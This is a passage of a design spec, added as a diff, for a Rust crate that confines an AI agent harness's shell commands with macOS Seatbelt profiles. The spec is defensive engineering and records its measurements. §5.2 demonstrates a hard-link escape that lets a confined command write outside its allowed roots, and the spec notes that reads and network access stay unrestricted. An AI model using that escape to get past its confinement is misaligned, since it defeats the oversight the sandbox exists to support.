@@ -1,0 +1,799 @@
+# `sandbox` — Design Spec
+
+OS confinement as a pure function. Given an argv and a policy, return the argv to spawn
+instead — plus an honest label saying what that confinement actually achieves.
+
+Binding parent decisions: [docs/design.md](../design.md) 2.6 (OS sandboxing built in, macOS
+Seatbelt first, Landlock/bwrap later, behind the orchestrator seam; honesty labels `full |
+partial`, file-effects only), 2.5 (the `ToolOrchestrator` choke point — which lives in `core`,
+**not here**), 4.2 (crate graph: `sandbox` has zero internal dependencies), 4.3 (typed errors;
+constants cite their motivating incident), 1.7 (additions must earn their place). Prior art:
+`reports/codex.md` (Seatbelt parameterization, denials returned to the model, fail-closed
+degradation) and `reports/deepseek-harness.md` (the `confine(argv, policy)` seam, `full |
+partial` as a *reported fact*, "a policy fence, not a kernel boundary").
+
+Status: spec, pre-implementation. Plan:
+[docs/plans/sandbox-crate-plan.md](../plans/sandbox-crate-plan.md).
+
+**Everything empirical in this document was measured on this machine** — macOS 26.5.2 (build
+25F84), `/usr/bin/sandbox-exec`, rustc 1.96.1. Findings that changed a decision are marked
+**[measured]** and the observation is quoted. Several of them contradict the profile shape this
+spec started with; §4.1 is the largest.
+
+---
+
+## 1. What this crate is, and is not
+
+```
+   core (ToolOrchestrator)                     sandbox (this crate)
+   ┌──────────────────────────┐                ┌────────────────────────────────┐
+   │ approve → sandbox → run  │  confine(argv, │  argv + policy → argv'          │
+   │          ↑ escalate      │  &policy) ───▶ │  + Enforcement (the label)      │
+   └──────────────────────────┘                │  no spawn, no io::Command, no   │
+        knows about the loop                   │  knowledge of tools or turns    │
+                                               └────────────────────────────────┘
+```
+
+**`sandbox` is a total, side-effect-free function from `(argv, policy)` to `(argv', label)`.**
+It does not spawn, does not read config, does not log, does not know what a tool is, and does
+not know that an agent loop exists. Composition is `core`'s job (design.md 2.5); this crate's
+whole surface is one function and the types on either side of it.
+
+Three things follow, and each is load-bearing later:
+
+1. **It is trivially testable.** Profile generation is string equality on any platform; real
+   enforcement is a handful of `std::process::Command` spawns behind `cfg(target_os = "macos")`
+   (§8). There is no mock anywhere.
+2. **It has no dependencies.** Internal: none, per the ALLOWED map. External: none — a
+   generated profile string and `std::process` argv are the entire mechanism. `EXTERNAL` in
+   `check_boundaries.py` already lists `sandbox: set()`, and this spec keeps it that way.
+3. **It cannot silently become a no-op**, because it does not perform the action it would be
+   failing to constrain. A caller that ignores the label still has to spawn the argv it was
+   handed. §5.3 covers how much of that is enforceable in the type system and how much is not.
+
+**What it is not:** it is not a container, not a VM, not a syscall filter, and not a network
+control. §5 says so in the type system rather than only in prose, because "a no-op that looks
+like a sandbox" is precisely the failure mode dsh's design warns about.
+
+---
+
+## 2. The seam
+
+> **Ruling: one public function, `confine`, returning a `ConfinedCommand` that hands over the
+> argv and the enforcement label together.**
+
+```rust
+/// Transform a command into a confined invocation of the same command.
+///
+/// Total: every input produces a `ConfinedCommand`. There is no error path, because
+/// everything that can be wrong about a policy was rejected when the policy was built
+/// (`SandboxPolicy::new`), and everything that can be wrong about a *platform* is reported
+/// as `Enforcement::Unenforced` rather than thrown.
+pub fn confine(command: &[String], policy: &SandboxPolicy) -> ConfinedCommand;
+```
+
+```rust
+#[must_use = "a ConfinedCommand that is never spawned confines nothing"]
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct ConfinedCommand { /* private */ }
+
+impl ConfinedCommand {
+    /// The argv to spawn **and** the label describing what confining it achieved.
+    ///
+    /// These are returned together, and there is no accessor that yields the argv alone,
+    /// because a caller that can get the command without the label will eventually be a
+    /// caller that spawns without reading it (§5.3).
+    pub fn into_parts(self) -> (Vec<String>, Enforcement);
+
+    /// Peek at the label without consuming — for logging before the spawn decision.
+    pub fn enforcement(&self) -> Enforcement;
+
+    /// The generated Seatbelt profile, when there is one. `None` off macOS.
+    /// Present so `core` can log the exact text that was enforced (§9).
+    pub fn profile(&self) -> Option<&str>;
+
+    /// The full one-line honesty label (§5.4).
+    pub fn label(&self) -> String;
+}
+```
+
+`confine` is **total on purpose**. Two alternatives were considered and rejected:
+
+| Shape | Verdict |
+|---|---|
+| `confine(...) -> Result<ConfinedCommand, SandboxError>` | **Rejected.** The only real errors are policy-construction errors (a relative root, an unresolvable root), and those belong at construction time where the caller has context to fix them. Making `confine` fallible would push a `?` into every call site for errors that cannot occur there. |
+| `confine(...) -> Option<ConfinedCommand>`, `None` = unsupported platform | **Rejected, and this is the important one.** `None` invites `unwrap_or_else(|| plain_command)` — the silent no-op, written by a well-meaning caller in one line. Unsupported platforms must come back through the *same* channel as supported ones, carrying a reason. §6. |
+
+### 2.1 There is no "off"
+
+> **Ruling: `SandboxPolicy` has no `Disabled`/`DangerFullAccess` variant, and `confine` has no
+> bypass. Running unconfined is the *absence of a call to this crate*.**
+
+design.md 2.5's orchestrator escalates: an approved command may need to run outside the
+sandbox. Codex models that as `SandboxType::None`; dsh as `danger-full-access`. Both are
+reasonable, and both put a value inside the sandbox vocabulary that means "no sandbox" — a
+value that reads, at every downstream site, exactly like the ones that do confine something.
+
+Making it a *missing call* instead is louder in the only place that matters: the escalation
+path in `core` is then a visible, greppable branch that does not mention this crate, rather
+than a policy field set to a benign-looking constant three layers away. `core` still records
+the escalation as an event; it just does not launder it through a type whose name says
+"sandbox".
+
+The cost is honest: this crate cannot stop `core` from spawning whatever it likes. It never
+could — it does not spawn. What it can refuse to do is *supply a sandbox-shaped object that
+sandboxes nothing*, and it refuses.
+
+---
+
+## 3. `SandboxPolicy` — a vocabulary that covers file writes and says so
+
+```rust
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct SandboxPolicy {
+    /// Deny-by-default: anything not under one of these is not writable.
+    /// Canonical, absolute, sorted, de-duplicated, non-nested (§3.1).
+    writable_roots: Vec<WritableRoot>,
+
+    /// Not a setting. The only value is `Network::Uncontrolled` (§3.4).
+    pub network: Network,
+
+    /// Not a setting. The only value is `Reads::Unrestricted` (§3.3).
+    pub reads: Reads,
+}
+
+impl SandboxPolicy {
+    /// Writes are permitted under these roots and nowhere else.
+    pub fn new(writable_roots: impl IntoIterator<Item = PathBuf>) -> Result<Self, PolicyError>;
+
+    /// No writable roots: every file write is denied. Equivalent to `new([])`, named
+    /// because "read only" is what the caller means and an empty vec is not obviously that.
+    pub fn read_only() -> Self;
+
+    pub fn writable_roots(&self) -> &[WritableRoot];
+}
+```
+
+### 3.1 Writable roots are canonicalized, and this is not a nicety — **[measured]**
+
+> **Ruling: `SandboxPolicy::new` resolves every root with `std::fs::canonicalize` and rejects
+> anything it cannot resolve. A root that does not exist is a `PolicyError`, not a warning.**
+
+The measurement that forces this:
+
+```
+root = /tmp/hsbtest          write to /tmp/hsbtest/x          → Operation not permitted
+root = /tmp/hsbtest          write to /private/tmp/hsbtest/x  → Operation not permitted
+root = /private/tmp/hsbtest  write to /tmp/hsbtest/x          → ok
+root = /private/tmp/hsbtest  write to /private/tmp/hsbtest/x  → ok
+```
+
+On macOS `/tmp` is a symlink to `/private/tmp`. Seatbelt resolves the *path being written*
+against the *literal text of the subpath filter*, so an unresolved root matches **nothing at
+all** — including itself. A policy naming `/tmp/work` as writable produces a sandbox in which
+`/tmp/work` is not writable.
+
+This fails closed, which is the good direction, but it fails *confusingly*: every write is
+denied and the policy looks correct. Under any home directory reached through a symlink, or
+any macOS firmlink, the same trap is live. Canonicalizing at construction removes the class.
+
+Rejecting missing roots (rather than codex's richer `missing_path_behavior`) is the v1 cut:
+canonicalizing a path that does not exist is exactly where this bug walks back in, and every
+root `core` will actually pass — the workspace cwd, `TMPDIR` — exists before the first tool
+runs. §10 Q2 keeps the extension open.
+
+```rust
+#[derive(Debug, Clone, PartialEq, Eq)]
+#[non_exhaustive]
+pub enum PolicyError {
+    /// A relative root is silently accepted by `sandbox-exec` and matches nothing —
+    /// the same trap as an unresolved symlink, with no error to notice. **[measured]**
+    RootNotAbsolute { root: PathBuf },
+    /// `canonicalize` failed: the root does not exist, or a component is not a directory.
+    RootUnresolvable { root: PathBuf, kind: std::io::ErrorKind },
+}
+```
+
+`RootNotAbsolute` exists because of a second measurement: `-D WRITABLE_ROOT_0=relative/dir` is
+accepted by `sandbox-exec` without complaint and produces a rule matching nothing. `canonicalize`
+would *also* catch it in most cases (by resolving against the process cwd — a different wrong
+answer), so the check is explicit and comes first.
+
+`PolicyError` carries `io::ErrorKind`, not `io::Error`, so the whole error type stays `Clone +
+PartialEq` and can be compared in a test without contortion.
+
+**Normalization.** `new` sorts, de-duplicates, and drops any root nested inside another. Sorting
+makes profile generation deterministic (a string test can pin the output); dropping nested roots
+removes a rule that grants nothing new. Both are observable and both get tests.
+
+### 3.2 Deny-by-default, for writes
+
+Not a question worth an essay: writes are denied unless a root permits them. The alternative —
+enumerate denied paths — loses to the first path nobody thought of, which is how every
+blocklist ends. Codex, dsh, and Apple's own profiles all deny-then-carve.
+
+What *is* worth stating: **the deny is scoped to writes, not to everything.** That is §4.1, and
+it is the single largest ruling in this document.
+
+### 3.3 Reads: no field — **[measured]**
+
+> **Ruling: v1 does not restrict reads, and `SandboxPolicy` has no `readable_roots` field.
+> `reads: Reads::Unrestricted` is a marker, not a knob.**
+
+```rust
+/// What this policy says about reads. One variant, deliberately.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+#[non_exhaustive]
+pub enum Reads {
+    /// v1 does not restrict reads at all. Every file the invoking user can read, the
+    /// confined command can read — including credentials, SSH keys, and shell history.
+    Unrestricted,
+}
+```
+
+A `readable_roots: Vec<PathBuf>` that is always empty-meaning-everything is worse than no
+field: someone eventually fills it, gets no enforcement, and believes otherwise. An
+always-`Unrestricted` enum cannot be filled in, and adding a second variant later is a
+compile-time event at every construction site.
+
+Why defer rather than implement: read restriction is the expensive capability, not the cheap
+one. Codex emits deny-read globs as anchored regexes and must *also* emit `file-write-unlink`
+denials for the same paths, so a hidden file cannot be probed by trying to unlink it; and
+codex's own invariant `unsandboxed_execution_allowed(p) = !p.has_denied_read_restrictions()`
+exists because deny-read is what makes escalation unsound. That is a subsystem, not a field.
+Measured here, the cheap version is also actively broken: under a read-denying profile the
+toolchain fails in ways that have nothing to do with policy (§4.1's table is the same
+phenomenon one capability over).
+
+The honest consequence is stated per-invocation in the label, not buried here (§5.4).
+
+### 3.4 Network: a marker that cannot be set — **[measured]**
+
+```rust
+/// What this policy says about the network. One variant, deliberately.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+#[non_exhaustive]
+pub enum Network {
+    /// v1 does not control the network. A confined command may open any socket the
+    /// invoking user may open. This is not a default that can be changed — it is what
+    /// the sandbox vocabulary covers.
+    Uncontrolled,
+}
+```
+
+design.md 2.6 says file-effects only, and dsh states the rule this follows: network, sockets,
+process visibility, and syscalls are out of scope *at every layer*, because isolating them
+means swapping whole capability seams (container, microVM), not adding a sandbox backend.
+
+The measurement makes this sharper than a docs note. A `(deny default)` profile **does** block
+the network as a side effect:
+
+```
+(deny default) + (allow file-read*) …   curl https://example.com → http_code 000
+(allow default) + (deny file-write*) …  curl https://example.com → http_code 200
+```
+
+So the choice was live: leave network incidentally blocked, or allow it explicitly.
+
+> **Ruling: the generated profile matches the stated vocabulary exactly. §4.1's shape leaves
+> network permitted by construction; `Network::Uncontrolled` is therefore true, not merely
+> claimed.**
+
+Incidental blocking was rejected for three reasons. It is unaudited (nobody wrote a rule, so
+nobody tested it, so nobody may rely on it). It would differ per backend — Landlock cannot
+express it at all — so the same policy would mean different things on two platforms while
+reporting the same label. And it presents to the model as a *silent* failure: `curl` returning
+`000` with exit 0 is not a denial the agent can reason about, which is the opposite of codex's
+rule that sandbox denials go back to the model as denials.
+
+---
+
+## 4. The Seatbelt profile
+
+### 4.1 `(allow default)` + `(deny file-write*)`, not `(deny default)` — **[measured]**
+
+> **Ruling: the generated profile allows everything and then denies file writes outside the
+> writable roots. It does not start from `(deny default)`.**
+
+This reverses the shape the spec started with and the shape codex uses, so the evidence is
+worth showing in full. Under `(deny default) (allow file-read*) (allow process-exec)
+(allow process-fork) (allow file-write* (subpath (param "WRITABLE_ROOT_0")))`:
+
+| Command | Result under `(deny default)` | Under `(allow default)` |
+|---|---|---|
+| `echo x > /dev/null` | `Operation not permitted` | ok |
+| `uname -a` | `uname: sysctl: Operation not permitted` | ok |
+| `hostname` | `hostname: gethostname: Operation not permitted` | ok |
+| `git status` | `couldn't get path of DARWIN_USER_TEMP_DIR`, then `couldn't create cache file '/tmp/xcrun_db-…'` | ok |
+| `curl https://example.com` | `http_code 000` | `http_code 200` |
+| write inside a writable root | ok | ok |
+| write outside every root | denied | denied |
+
+`(deny default)` denies sysctls, mach lookups, process info, and sockets — a vastly larger
+surface than "file effects", and one that this project has neither audited nor tested. Codex
+can afford it because it maintains three `.sbpl` files and has tuned them against real usage
+for years; the failure mode of trying that here is not insecurity but a bash tool that breaks
+on `uname` and reports it as a sandbox denial.
+
+Choosing `(allow default)` makes the profile mean *exactly* what §3 says the vocabulary is. It
+is a weaker posture, and this document does not pretend otherwise — §5 is where that gets
+labeled rather than glossed.
+
+The generated profile, in full, for a policy with two writable roots:
+
+```scheme
+(version 1)
+;; Generated by hephaestus-sandbox. Do not edit; edit the policy.
+;; Vocabulary: file writes only. Reads are unrestricted and the network is
+;; uncontrolled, by construction, not by omission (docs/design/sandbox-crate.md §3).
+(allow default)
+(deny file-write*)
+(allow file-write*
+  (literal "/dev/null")
+  (literal "/dev/zero")
+  (literal "/dev/random")
+  (literal "/dev/urandom")
+  (literal "/dev/stdin")
+  (literal "/dev/stdout")
+  (literal "/dev/stderr")
+  (literal "/dev/tty")
+  (subpath "/dev/fd"))
+(allow file-write* (subpath (param "WRITABLE_ROOT_0")))
+(allow file-write* (subpath (param "WRITABLE_ROOT_1")))
+```
+
+**Rule order does not matter — [measured].** SBPL resolves by filter specificity, not by last
+match: moving `(deny file-write*)` after the writable-root allow produced identical results on
+both an in-root and an out-of-root write. The generated order is deny-then-allow anyway,
+because that is how the rule is meant to be read, but no correctness claim rests on it.
+
+### 4.2 The `/dev` carve-out is required, not cosmetic — **[measured]**
+
+`(deny file-write*)` denies `/dev/null`. Without the carve-out, `cmd > /dev/null` — present in
+a large fraction of shell one-liners — fails with `Operation not permitted`, and a confined
+`curl -o /dev/null` exits 56 having actually completed the request. The failure looks like a
+policy denial and is not one.
+
+`/dev/stdout` and `/dev/stderr` are symlinks into `/dev/fd`, so `(literal "/dev/stdout")` alone
+is not enough — measured: `echo x > /dev/stdout` was still denied until `(subpath "/dev/fd")`
+was added. Both forms are emitted.
+
+**Inherited descriptors are unaffected — [measured].** A confined process writes to an
+already-open stdout pipe normally; `(deny file-write*)` gates `open`, not `write` on a
+descriptor the parent handed over. So the carve-out is only about commands that name the device
+by path, and nothing in `core`'s output plumbing depends on it.
+
+The carve-out list is a fixed compile-time constant. It is not policy-derived, not
+configurable, and not extensible at runtime — it is the set of device paths that make a shell
+behave like a shell.
+
+### 4.3 Paths never enter the profile text — **[measured]**
+
+> **Ruling: every writable root is passed as `-D WRITABLE_ROOT_<n>=<path>` and referenced as
+> `(param "WRITABLE_ROOT_<n>")`. No path is ever interpolated into profile text, so there is no
+> escaping function, and therefore no escaping bug.**
+
+This is codex's mechanism and the reason to copy it is exactly this: the interesting question
+"how do you escape a path containing a `"` in SBPL?" has the answer "you don't". Measured, with
+the path passed as a `-D` value:
+
+| Root | Result |
+|---|---|
+| `…/we"ird (dir)` | in-root write ok |
+| `…/a=b` | in-root write ok (`-D` splits on the *first* `=`) |
+| `…/new\nline` | in-root write ok |
+
+The only string literals in a generated profile are the compile-time `/dev` constants in §4.1.
+That is a property worth a test of its own: **the generated profile is byte-identical for every
+policy with the same number of roots**, whatever those roots are. Task 2 pins it.
+
+A path containing a NUL cannot exist, and a path that is not valid UTF-8 cannot be a `String`
+in the argv this crate returns — §10 Q3.
+
+**Fail-closed on a missing param — [measured].** If the profile references
+`(param "WRITABLE_ROOT_0")` and no `-D` supplies it, `sandbox-exec` exits 65 with `invalid data
+type of path filter; expected pattern, got boolean` and **does not run the command**. Same for a
+malformed profile: exit 65, nothing executed. Generation and parameter supply are driven by the
+same `writable_roots` vec, so they cannot disagree — but if a future edit made them disagree,
+the result is a hard failure, not an unsandboxed run.
+
+### 4.4 `-p`, not `-f`
+
+`sandbox-exec` accepts a profile file (`-f`) or a profile string (`-p`). `-p` is chosen: `-f`
+requires writing a temp file, and this crate performs no IO — which would also mean writing the
+profile into a directory whose writability the profile itself governs, an ordering knot worth
+not tying. Measured: 573 bytes for a one-root policy (54 more per additional root) against an
+`ARG_MAX` of 1,048,576, so argv pressure is not a consideration until roots number in the
+thousands. The §4.1 profile was also run verbatim, UTF-8 comment characters and all —
+`sandbox-exec` accepts it.
+
+The argv:
+
+```
+/usr/bin/sandbox-exec -p <profile> -D WRITABLE_ROOT_0=<root0> [-D …] -- <command…>
+```
+
+- **`/usr/bin/sandbox-exec` is an absolute constant**, never resolved through `PATH` (codex
+  pins it for the same reason: a `PATH` entry the agent itself can write is a trivial bypass).
+  It carries an inline comment naming that, per AGENTS.md's no-unexplained-constants rule.
+- **`--` is emitted** even though measured to be unnecessary for well-formed commands, because
+  it costs one argv slot and removes the class where a command's own leading `-` argument is
+  read as a `sandbox-exec` option.
+- **An empty `command`** produces this argv with nothing after `--`. `sandbox-exec` then prints
+  its usage and exits without running anything — measured. Fail-closed with no extra error type.
+- **`sandbox-exec` is deprecated** in Apple's man page and has been for years, while remaining
+  the mechanism every macOS harness in `reports/` uses. §10 Q1.
+
+Exit codes pass through unchanged — measured: `exit 7` → 7, unknown command → 127. `core` needs
+no translation layer.
+
+### 4.5 Distinguishing a denial from a broken runner
+
+dsh keeps per-backend `DENIAL_SIGNATURES` and `RUNNER_FAILURE_RULES` to separate "confinement
+blocked it" from "the sandbox itself broke". The measured signatures:
+
+| Condition | stderr | exit |
+|---|---|---|
+| Policy denial | the *child's* message, ending `Operation not permitted` (EPERM) | the child's own |
+| Bad profile / missing param | `sandbox-exec: …` on the first line | 65 |
+| No command supplied | `Usage: sandbox-exec [options] command [args]` | non-zero |
+
+**This crate does not classify anything**, because classification requires the child's output
+and this crate never spawns. It exports the facts `core` needs to do it — the `sandbox-exec:`
+prefix and the pinned interpreter path are public constants — and `core` owns the rule. Recorded
+here so that when `core` writes it, it is not re-derived from scratch. §7.
+
+---
+
+## 5. Honesty
+
+### 5.1 Two axes, deliberately separated
+
+Conflating them is how a sandbox report becomes a lie by accident:
+
+- **Vocabulary** — *what can the policy even talk about?* File writes. Encoded in §3.3/§3.4 as
+  markers that cannot be set to anything else. This axis does not vary by platform.
+- **Enforcement** — *did the backend enforce the vocabulary it was given?* Varies by platform,
+  and is a **reported fact** per invocation (dsh's rule), never a configured claim.
+
+So "the network is uncontrolled" is not an enforcement failure — it is the vocabulary working
+as designed. Whereas "a write landed outside every writable root" *is* an enforcement failure,
+and §5.2 is the one this crate has.
+
+```rust
+#[must_use = "the enforcement label is the honest answer to `was this actually sandboxed?`; \
+              discarding it is the failure mode this type exists to prevent"]
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+#[non_exhaustive]
+pub enum Enforcement {
+    /// The backend enforces every rule the policy expresses, with no known gap.
+    Full { backend: Backend },
+    /// The backend enforces the policy with known, enumerated gaps.
+    Partial { backend: Backend, caveats: &'static [Caveat] },
+    /// Nothing was confined. The command runs exactly as it would have unconfined.
+    Unenforced { reason: Unenforced },
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+#[non_exhaustive]
+pub enum Backend { MacosSeatbelt }
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+#[non_exhaustive]
+pub enum Caveat { HardLinkTraversal }
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+#[non_exhaustive]
+pub enum Unenforced {
+    /// No backend is implemented for this platform. `os` is `std::env::consts::OS`.
+    UnsupportedPlatform { os: &'static str },
+}
+```
+
+`caveats` is `&'static [Caveat]` because the caveat set is a property of the backend, not of
+the invocation — fixed at compile time, no allocation, and `Enforcement` stays `Copy`.
+
+### 5.2 macOS Seatbelt reports `Partial`, and here is the escape — **[measured]**
+
+```
+$ ln  outside/target.txt  work/hardlink.txt      # created before confinement
+$ sandbox-exec … -D WRITABLE_ROOT_0=…/work  sh -c 'echo HARDLINK_WROTE > work/hardlink.txt'
+$ cat outside/target.txt
+HARDLINK_WROTE
+```
+
+A hard link inside a writable root, pointing at a file outside every writable root, is writable
+through the in-root path. Seatbelt filters on the path presented, and a hard link is a second
+legitimate name for the same inode — so the policy is enforced exactly as written and the file
+outside the roots changes anyway. Codex documents the same hazard from the other direction: even
+a fully path-constrained `apply_patch` is auto-approved only when a platform sandbox is
+available, *because a target path could be a hard link out of the writable roots*.
+
+Symlinks, by contrast, are **not** an escape — measured: a symlink inside a writable root
+pointing outside it is denied, because Seatbelt resolves it before matching.
+
+> **Ruling: `Backend::MacosSeatbelt` always reports `Partial { caveats: &[HardLinkTraversal] }`.
+> No v1 backend ever returns `Full`.**
+
+`Full` remains in the vocabulary — it is what a future backend earns by closing its last known
+gap — but nothing constructs it today, and Task 4 pins that with a test. A label the code cannot
+currently produce is the strongest available statement that it is not being produced.
+
+This is dsh's "a policy fence, not a kernel boundary" in one concrete, reproducible sentence,
+and it is why the label is `Partial` rather than a footnote under `Full`.
+
+### 5.3 What "never a silent no-op" can and cannot mean
+
+Three mechanisms, in descending order of strength, stated plainly so the guarantee is not
+overclaimed:
+
+1. **Unsupported platforms come back through the same channel.** `confine` on Linux returns a
+   `ConfinedCommand` like any other, carrying `Unenforced { UnsupportedPlatform { os } }`. There
+   is no `Option`, no `cfg`-gated absent function, and no build failure — so a caller cannot
+   route around the label by pattern-matching a `None` (§2, §6).
+2. **The argv cannot be obtained without the label.** `into_parts` is the only consuming
+   accessor and returns the pair. Discarding the label requires writing `let (argv, _) =` — a
+   visible, greppable act, and `Enforcement` is `#[must_use]` so even that reads as a decision.
+3. **`ConfinedCommand` is `#[must_use]`**, so calling `confine` and dropping the result warns.
+
+What this does **not** do is prevent `core` from spawning the original command. It cannot: this
+crate does not spawn, and §2.1 is a deliberate decision to keep it that way. The claim being
+made is bounded and exact: *you cannot get a confinement from this crate without also getting
+its honest description.* `core`'s obligation — record the label as an event on every tool
+execution — is `core`'s to keep, and is written into its brief in §7.
+
+### 5.4 The one-line label
+
+`ConfinedCommand::label()` produces the string `core` logs and, following codex's rule that
+denials go back to the model, may surface to the agent. It splices the policy's root count into
+`Display for Enforcement` — the count is a *policy* fact, so `Enforcement` does not carry it
+(a future backend would have to remember to populate a field about something it does not know):
+
+```
+partial (macos-seatbelt): file writes confined to 2 roots; reads unrestricted; network
+uncontrolled; hard links out of a writable root are not blocked
+```
+
+```
+unenforced (linux): no sandbox backend is implemented for this platform; the command ran
+with the full authority of the invoking user
+```
+
+Both clauses that are *not* enforcement facts — reads and network — appear in every line,
+including the `unenforced` one, so a reader who never opens this document still learns the
+vocabulary's shape from the label itself. `Caveat::reason()` and `Unenforced::reason()` supply
+the clauses; `Display for Enforcement` composes everything it actually knows, and `label()`
+adds the root count (`all file writes denied` when there are none — "confined to 0 roots"
+reads like a bug).
+
+---
+
+## 6. Platforms that are not macOS
+
+> **Ruling: one branch, `cfg(target_os = "macos")`. Everything else returns the command
+> unchanged with `Unenforced { UnsupportedPlatform { os: std::env::consts::OS } }`.**
+
+There are no Landlock or bwrap function stubs, no `todo!()`, and no trait with one
+implementation. Reasons, in order of weight:
+
+1. **A stub is a lie with a schedule.** A `fn landlock_confine(...) -> ConfinedCommand` that
+   returns the input unchanged is a silent no-op wearing the name of a sandbox — the exact
+   artifact this design exists to prevent. The honest stub for an unimplemented backend is *the
+   absence of the backend* plus a label saying so.
+2. **A trait would have one implementor.** `confine` is a `match` on the platform; a
+   `SandboxBackend` trait adds a dispatch layer to make one arm look like many. It arrives when
+   the second backend does, and refactoring a private `match` into a trait is a mechanical
+   change no caller sees.
+3. **Linux sandboxing is already a docs/experiments entry**, with the hypothesis and the
+   evidence trail written (`reports/codex.md`, `reports/deepseek-harness.md`). Per AGENTS.md,
+   a deferred capability lives there until its hypothesis is tested. Task 5 sharpens that entry
+   with what the measurements here imply for it.
+
+What Task 5 records for whoever implements Linux, because it is discovered knowledge and would
+otherwise be re-derived:
+
+- **Landlock cannot express the network at all** (in the ABI generations codex targets), and
+  cannot express restricted reads — codex's legacy Landlock path is used only when the split
+  policy round-trips losslessly. Under this crate's vocabulary that is not a limitation, which
+  is a point in favor of the vocabulary.
+- **bwrap may be setuid**, so `PR_SET_NO_NEW_PRIVS` breaks it; codex re-execs
+  `codex-linux-sandbox --apply-seccomp-then-exec` inside the namespace rather than fighting it.
+- **`Caveat::HardLinkTraversal` is macOS-specific in its *phrasing*, not its *existence***: a
+  bind-mount-based bwrap policy has different escapes, so a Linux backend adds its own caveats
+  rather than inheriting these.
+
+---
+
+## 7. Seams for `core`
+
+Written down here so `core`'s brief inherits them instead of rediscovering them:
+
+- **Record the label.** Every confined tool execution logs its `Enforcement`. Per design.md
+  3.10 metrics are events; the enforcement label belongs with them, and a session whose log
+  cannot answer "was that command sandboxed?" has lost the point of §5.
+- **`TMPDIR` must be a writable root — [measured].** Under a cwd-only policy,
+  `echo t > "$TMPDIR/probe"` is denied. Many tools treat a writable temp as ambient. `core`
+  composes the root list (workspace cwd + `TMPDIR`, at least); this crate takes no position on
+  which paths, only on what a root means.
+- **A cold `cargo` build needs `~/.cargo` writable.** A warm `cargo check` succeeded under a
+  workspace-only root — measured — but registry and git-checkout caches live outside the
+  workspace. That is a policy-composition question for `core`, and a good early test of whether
+  the writable-root list is expressive enough.
+- **Classify denials, and return them to the model.** §4.5 has the signatures. Codex's
+  `OnRequest` posture — do not re-prompt to run unsandboxed, hand the denial to the model —
+  is the behavior design.md 2.5's policy seam should default to.
+- **Escalation does not call `confine`** (§2.1).
+
+---
+
+## 8. Testing without flakiness
+
+Two layers, and the split is what keeps the real-`sandbox-exec` tests trustworthy.
+
+**Layer 1 — profile generation, platform-independent.** `seatbelt_profile(&policy)` is a pure
+`String`. Tests assert full-text equality, determinism across root orderings, byte-identity
+across hostile root spellings (§4.3), and that no root path appears anywhere in the output. These
+run on every platform, in CI, on a machine with no `sandbox-exec` at all.
+
+**Layer 2 — real enforcement, `#![cfg(target_os = "macos")]`.** An integration test spawns
+`/bin/sh` through the confined argv and asserts on the filesystem:
+
+- a write **inside** a writable root succeeds and the file contains what was written;
+- a write **outside** every writable root fails, and the file does not exist;
+- `read_only()` denies a write to a directory that exists and is otherwise writable;
+- a symlink inside a root pointing outside it is denied (pinning §5.2's asymmetry);
+- a hard link inside a root pointing outside it **succeeds** — the caveat is a *test*, not only
+  a doc sentence, so the day it stops being true the label gets to change;
+- `echo x > /dev/null` succeeds (pinning §4.2);
+- exit codes pass through.
+
+Flakiness is designed out rather than retried away:
+
+| Hazard | Removal |
+|---|---|
+| Network reachability | No test touches the network. `Network::Uncontrolled` is asserted by the *absence* of a deny rule in the layer-1 string test. |
+| Shared temp state | Every test builds its own directory under `std::env::temp_dir()` with a unique name, canonicalizes it (§3.1 — under `/var/folders` symlinks this is not optional), and removes it at the end. |
+| Machine-specific paths | Nothing is hard-coded; roots come from `temp_dir()`. |
+| `sandbox-exec` absent | It is part of the base OS at a pinned absolute path. If a future macOS removes it, these tests fail loudly — which is the correct outcome, since `confine` would then be producing an argv that cannot run. |
+| Timing | No sleeps, no ports, no concurrency. Every test is one blocking `Command::output()`. |
+
+Layer 2 is the only place this crate spawns a process, and it is a test.
+
+---
+
+## 9. Worked example — one bash invocation, confined
+
+`core` wants to run the agent's `bash` tool call `cargo test --lib 2>&1 | tail -20` in a
+workspace at `/Users/dev/proj`, with `TMPDIR` writable.
+
+```rust
+let policy = SandboxPolicy::new([
+    PathBuf::from("/Users/dev/proj"),
+    std::env::temp_dir(),           // /var/folders/6d/…/T/  → canonicalized (§3.1)
+])?;
+
+let command = vec![
+    "/bin/bash".to_string(),
+    "-lc".to_string(),
+    "cargo test --lib 2>&1 | tail -20".to_string(),
+];
+
+let confined = confine(&command, &policy);
+let label = confined.label();               // logged before anything is spawned
+let (argv, enforcement) = confined.into_parts();
+```
+
+**The exact generated profile** (`confined.profile()`), byte for byte:
+
+```scheme
+(version 1)
+;; Generated by hephaestus-sandbox. Do not edit; edit the policy.
+;; Vocabulary: file writes only. Reads are unrestricted and the network is
+;; uncontrolled, by construction, not by omission (docs/design/sandbox-crate.md §3).
+(allow default)
+(deny file-write*)
+(allow file-write*
+  (literal "/dev/null")
+  (literal "/dev/zero")
+  (literal "/dev/random")
+  (literal "/dev/urandom")
+  (literal "/dev/stdin")
+  (literal "/dev/stdout")
+  (literal "/dev/stderr")
+  (literal "/dev/tty")
+  (subpath "/dev/fd"))
+(allow file-write* (subpath (param "WRITABLE_ROOT_0")))
+(allow file-write* (subpath (param "WRITABLE_ROOT_1")))
+```
+
+Note what is *not* in it: neither `/Users/dev/proj` nor the temp path appears anywhere. This
+profile text is produced for **every** two-root policy on this platform (§4.3).
+
+**The exact argv** (`argv`):
+
+```
+[0] /usr/bin/sandbox-exec
+[1] -p
+[2] (version 1)\n;; Generated by hephaestus-sandbox. …            ← the profile above, verbatim
+[3] -D
+[4] WRITABLE_ROOT_0=/Users/dev/proj
+[5] -D
+[6] WRITABLE_ROOT_1=/private/var/folders/6d/d29ky_2x69q99f_5qtkn44640000gn/T
+[7] --
+[8] /bin/bash
+[9] -lc
+[10] cargo test --lib 2>&1 | tail -20
+```
+
+Roots are sorted, so `/Users/dev/proj` is index 0 and the temp root is index 1 regardless of
+the order they were passed — which is what lets the layer-1 test pin argv as well as profile.
+The temp root is `/private/var/folders/…`, canonicalized: `std::env::temp_dir()` returns
